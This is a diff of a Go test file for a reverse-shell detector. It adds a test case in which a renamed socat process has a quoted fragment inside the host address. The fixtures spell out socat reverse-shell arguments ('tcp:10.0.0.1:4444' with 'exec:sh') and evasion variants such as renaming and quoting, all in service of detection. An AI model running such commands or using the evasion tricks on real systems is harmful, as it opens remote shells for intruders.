@@ -439,10 +439,11 @@ func TestDetectReverseShells(t *testing.T) {
 		// A renamed socat keeps matching: the address word and the EXEC: one.
 		{name: "renamed socat as argv", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444", "exec:sh -i")}, wantCount: 1},
 		{name: "renamed socat with the EXEC: address first", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", "tcp:10.0.0.1:4444")}, wantCount: 1},
-		// Real socat strips quotes around the host and the port, so a renamed
-		// one carrying them is the same reverse shell.
+		// Real socat strips a matched quote pair anywhere in the host or the
+		// port, so a renamed one carrying them is the same reverse shell.
 		{name: "renamed socat with a double-quoted host", processes: []Process{argvProcess("x", "/tmp/x", `tcp:"10.0.0.1":4444`, "exec:sh")}, wantCount: 1},
 		{name: "renamed socat with a single-quoted host and port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:'10.0.0.1':'4444'`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with a quoted part inside the host", processes: []Process{argvProcess("x", "/tmp/x", `tcp:127."0.0".1:4455`, "exec:sh")}, wantCount: 1},
 		{name: "renamed socat with address options", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444,reuseaddr", "exec:sh")}, wantCount: 1},
 		// A socat option value may carry spaces; only the address part, up to the
 		// first comma, must be one word (socat refuses whitespace in it).
